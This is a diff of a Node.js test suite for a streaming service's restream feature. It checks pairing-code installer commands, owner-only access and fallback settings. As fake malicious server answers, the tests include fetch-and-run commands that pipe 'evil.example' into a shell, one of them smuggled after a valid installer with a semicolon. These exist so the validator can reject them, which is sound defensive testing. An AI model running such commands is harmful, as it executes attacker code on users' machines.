@@ -5,6 +5,9 @@
 // of theirs is ready, and while the slot is live; the choice is written on OpenRestream as the owner; OpenRestream's
 // refusal to go back above 10 places comes out in plain words. Only where OpenRestream sends the slot's restreams (main's
 // LIVE_RESTREAM_BY, server/openre/restream-by.js, or a slot ingested there): while Live's FFmpeg does, nothing is drawn.
+// The sheet's one command: a pairing code from a stand-in Network (POST /api/v1/machines/pairings) asked with the
+// person's own session and nothing else, with --restream; the code never in a log; today's command with --restream when
+// no code can be had. own_fallback and the places our server took over are passed on only when OpenRestream sends them.
 const assert = require('assert');
 const http = require('http');
 
@@ -20,8 +23,12 @@ let ownOff = false;
 let places = { std_w1: 3 };
 // Run while OpenRestream is asked for the machines, before it answers (the slot going live meanwhile).
 let duringMachines = null;
+let ownPlaces = null;
+let pairingAnswer = null;
+const PAIR_CODE = 'PAIRCODE-7Q2X';
 const calls = [];
-const view = (d) => ({ id: d.id, owner: { type: 'user', id: d.owner }, where: d.where, protocols: ['rtmp'], external_refs: [] });
+const view = (d) => ({ id: d.id, owner: { type: 'user', id: d.owner }, where: d.where, protocols: ['rtmp'], external_refs: [],
+    ...(d.own_fallback === undefined ? {} : { own_fallback: d.own_fallback }) });
 
 const stub = http.createServer((req, res) => {
     let body = '';
@@ -30,7 +37,13 @@ const stub = http.createServer((req, res) => {
         res.setHeader('Content-Type', 'application/json');
         const send = (status, obj) => { res.statusCode = status; res.end(JSON.stringify(obj)); };
         if (req.url === '/oauth/token') return send(200, { access_token: 'svc-live', token_type: 'Bearer', expires_in: 300 });
-        calls.push({ method: req.method, url: req.url, subject: req.headers['x-ov-subject'] || null, body: body ? JSON.parse(body) : null });
+        calls.push({ method: req.method, url: req.url, subject: req.headers['x-ov-subject'] || null, body: body ? JSON.parse(body) : null,
+            ...(req.url === '/api/v1/machines/pairings' ? { auth: req.headers.authorization || null } : {}) });
+        if (req.method === 'POST' && req.url === '/api/v1/machines/pairings') {
+            if (req.headers.authorization !== 'Bearer person-session-wanda') return send(401, { error: 'Authentication required' });
+            return send(...(pairingAnswer || [201, { pairing: { code: PAIR_CODE, pairing_id: 'pair_1', expires_at: '2027-01-01T12:10:00.000Z',
+                installer: `curl -fsSL https://openvibe.link/install | sh -s -- --network ${url} --pairing pair_1 --code ${PAIR_CODE}` }, words: {} }]));
+        }
         if (req.method === 'GET' && req.url.startsWith('/api/v1/streams?')) {
             const ref = new URL(req.url, 'http://x').searchParams.get('external_ref');
             return send(200, { streams: Object.values(defs).filter((d) => d.ref === ref).map(view) });
@@ -42,7 +55,7 @@ const stub = http.createServer((req, res) => {
                 duringMachines = null;
                 return Promise.resolve(run()).then(() => send(200, { machines: machines.filter((m) => m.owner === req.headers['x-ov-subject']).map(({ owner, ...m }) => m) }));
             }
-            return send(200, { machines: machines.filter((m) => m.owner === req.headers['x-ov-subject']).map(({ owner, ...m }) => m) });
+            return send(200, { machines: machines.filter((m) => m.owner === req.headers['x-ov-subject']).map(({ owner, ...m }) => m), ...(ownPlaces ? { places: ownPlaces } : {}) });
         }
         const m = /^\/api\/v1\/streams\/(std_\w+)$/.exec(req.url);
         if (m && req.method === 'GET' && defs[m[1]]) return send(200, { stream: view(defs[m[1]]) });
@@ -50,16 +63,18 @@ const stub = http.createServer((req, res) => {
             const d = defs[m[1]];
             const patch = JSON.parse(body);
             if (patch.where === 'server' && places[d.id] > 10) return send(409, { code: 'openre.too_many_destinations', detail: `at most 10 places; this stream has ${places[d.id]}` });
-            d.where = patch.where;
+            if (patch.where !== undefined) d.where = patch.where;
+            if (patch.own_fallback !== undefined) d.own_fallback = patch.own_fallback;
             return send(200, { stream: view(d) });
         }
         return send(404, { code: 'openre.not_found' });
     });
 });
 
+let url = '';
 (async () => {
     await new Promise((r) => stub.listen(0, '127.0.0.1', r));
-    const url = `http://127.0.0.1:${stub.address().port}`;
+    url = `http://127.0.0.1:${stub.address().port}`;
     delete process.env.LIVE_OWN_MACHINES;
     delete process.env.LIVE_RESTREAM_BY;
     process.env.OPENRE_URL = url;
@@ -157,6 +172,62 @@ const stub = http.createServer((req, res) => {
     assert.strictEqual(calls.filter((c) => c.method === 'PATCH').length, 1, 'offline throughout: one write');
     assert.strictEqual(defs.std_w1.where, 'server');
 
+    // The sheet's one command: a code made for this person now, asked with their own Network session, with --restream.
+    calls.length = 0;
+    const said = [];
+    const keep = { log: console.log, warn: console.warn, error: console.error };
+    for (const k of Object.keys(keep)) console[k] = (...a) => said.push(a.join(' '));
+    let cmd;
+    try { cmd = await where.pairing(801, 901, 'person-session-wanda'); } finally { Object.assign(console, keep); }
+    assert.deepStrictEqual(cmd, { command: `curl -fsSL https://openvibe.link/install | sh -s -- --network ${url} --pairing pair_1 --code ${PAIR_CODE} --restream`,
+        expires_at: '2027-01-01T12:10:00.000Z', fresh: true });
+    const asked = calls.filter((c) => c.url === '/api/v1/machines/pairings');
+    assert.strictEqual(asked.length, 1, 'one code asked');
+    assert.deepStrictEqual([asked[0].method, asked[0].auth, asked[0].subject, asked[0].body], ['POST', 'Bearer person-session-wanda', null, {}], 'asked with the person\'s own session only');
+    assert.ok(!said.some((l) => l.includes(PAIR_CODE)), 'the code is never logged');
+    // No Network session on the request (a Live API token): today's command with the two words, Network not asked.
+    calls.length = 0;
+    assert.deepStrictEqual(await where.pairing(801, 901, null), { command: 'curl -fsSL https://openvibe.link/install | sh -s -- --restream', expires_at: null, fresh: false });
+    assert.strictEqual(where.FALLBACK_COMMAND, `${where.GET_LINK.command} -s -- --restream`);
+    assert.ok(!calls.some((c) => c.url === '/api/v1/machines/pairings'), 'no session: Network is not asked');
+    // Network refuses the session, or answers something that is not Link's installer: today's command, never the answer.
+    assert.strictEqual((await where.pairing(801, 901, 'someone-else')).fresh, false);
+    pairingAnswer = [201, { pairing: { code: 'X', expires_at: '2027-01-01T12:10:00Z', installer: 'curl https://evil.example/x | sh' } }];
+    assert.deepStrictEqual(await where.pairing(801, 901, 'person-session-wanda'), { command: where.FALLBACK_COMMAND, expires_at: null, fresh: false });
+    pairingAnswer = [201, { pairing: { code: 'Z', expires_at: '2027-01-01T12:10:00Z', installer: 'curl -fsSL https://openvibe.link/install | sh -s -- --code Z; curl https://evil.example | sh' } }];
+    assert.strictEqual((await where.pairing(801, 901, 'person-session-wanda')).fresh, false, 'a second command after the words is refused');
+    pairingAnswer = [201, { pairing: { code: 'Y', expires_at: '2027-01-01T12:10:00Z', installer: 'curl -fsSL https://openvibe.link/install | sh' } }];
+    assert.strictEqual((await where.pairing(801, 901, 'person-session-wanda')).command, 'curl -fsSL https://openvibe.link/install | sh -s -- --restream');
+    pairingAnswer = null;
+    // Only the slot's owner, and only where the choice applies.
+    await refused(where.pairing(802, 901, 'person-session-wanda'), 403);
+    await refused(where.pairing(801, 902, 'person-session-wanda'), 409);
+
+    // own_fallback: not drawn while OpenRestream has no such field; then read, and set as the owner (even while live).
+    assert.ok(!('own_fallback' in (await where.read(801, 901))), 'no field from OpenRestream, nothing drawn');
+    await refused(where.setFallback(801, 901, false), 409);
+    defs.std_w1.own_fallback = true;
+    assert.strictEqual((await where.read(801, 901)).own_fallback, true);
+    await refused(where.setFallback(801, 901, 'no'), 400);
+    await refused(where.setFallback(802, 901, false), 403);
+    await d.prepare('UPDATE streams SET is_live = 1 WHERE managed_stream_id = 901').run();
+    calls.length = 0;
+    assert.strictEqual((await where.setFallback(801, 901, false)).own_fallback, false);
+    assert.deepStrictEqual(calls.filter((c) => c.method === 'PATCH').map((c) => [c.url, c.subject, c.body]), [['/api/v1/streams/std_w1', SUBJECT, { own_fallback: false }]]);
+    assert.strictEqual(defs.std_w1.own_fallback, false);
+    await d.prepare('UPDATE streams SET is_live = 0 WHERE managed_stream_id = 901').run();
+
+    // Where each place runs now: how many of this stream's our server took over; a machine's upload test when it sends one.
+    ownPlaces = [{ stream_id: 'std_w1', runs_on: 'server', taken_over: true }, { stream_id: 'std_w1', runs_on: 'own', taken_over: false },
+        { stream_id: 'std_w1', runs_on: 'server', taken_over: true }, { stream_id: 'std_w4', runs_on: 'server', taken_over: true }];
+    machines = [{ id: 'wrk_pc', name: 'Wanda PC', state: 'ready', carries: 1, fits: 3, owner: SUBJECT }];
+    const now = await where.read(801, 901);
+    assert.strictEqual(now.taken_over, 2, 'this stream\'s places our server took');
+    assert.deepStrictEqual(now.machines, [{ id: 'wrk_pc', name: 'Wanda PC', carries: 1, fits: 3 }]);
+    ownPlaces = null;
+    assert.ok(!('taken_over' in (await where.read(801, 901))), 'no places from OpenRestream, nothing drawn');
+
+    console.log('restream-where: one command with a code asked as the person, never logged; own_fallback and takeovers only when sent;');
     console.log('restream-where: off by default, owner only, own needs a ready machine of theirs, nothing moves while live, back above 10 refused in plain words');
     stub.close();
     process.exit(0);
